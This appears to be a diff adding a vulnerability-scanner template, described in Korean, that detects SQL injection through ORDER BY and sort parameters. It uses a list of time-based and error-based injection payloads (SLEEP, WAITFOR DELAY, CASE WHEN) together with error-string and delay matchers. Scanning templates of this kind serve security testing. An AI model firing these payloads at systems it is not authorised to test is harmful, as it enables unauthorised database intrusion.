@@ -1,0 +1,37 @@
+id: sqli-orderby-sort
+
+info:
+  name: 'SQL Injection via ORDER BY / Sort Parameters'
+  severity: 'high'
+  description: |
+    sort, orderby, column 등 정렬 파라미터 SQLi 탐지.
+    컬럼명은 Prepared Statement로 바인딩 불가 → 특히 취약.
+    CASE WHEN / IF / 서브쿼리로 시간 지연 가능.
+
+definition:
+  method: ['GET', 'POST']
+  position: ['query', 'body', 'form_field']
+
+payloads:
+  - "name'"
+  - "1'"
+  - "name ASC,SLEEP(5)--"
+  - "(SELECT SLEEP(5))--"
+  - "CASE WHEN 1=1 THEN name ELSE id END"
+  - "IF(1=1,SLEEP(5),0)--"
+  - "1,(SELECT 1 FROM (SELECT(SLEEP(5)))a)--"
+  - "(SELECT 1 FROM (SELECT(SLEEP(5)))a)--"
+  - "1; WAITFOR DELAY '0:0:5'--"
+
+matchers-condition: or
+
+matchers:
+  - type: word
+    words:
+      - 'you have an error in your sql syntax'
+      - 'ora-'
+      - 'syntax error'
+      - 'unknown column'
+
+  - type: time
+    delay: 5
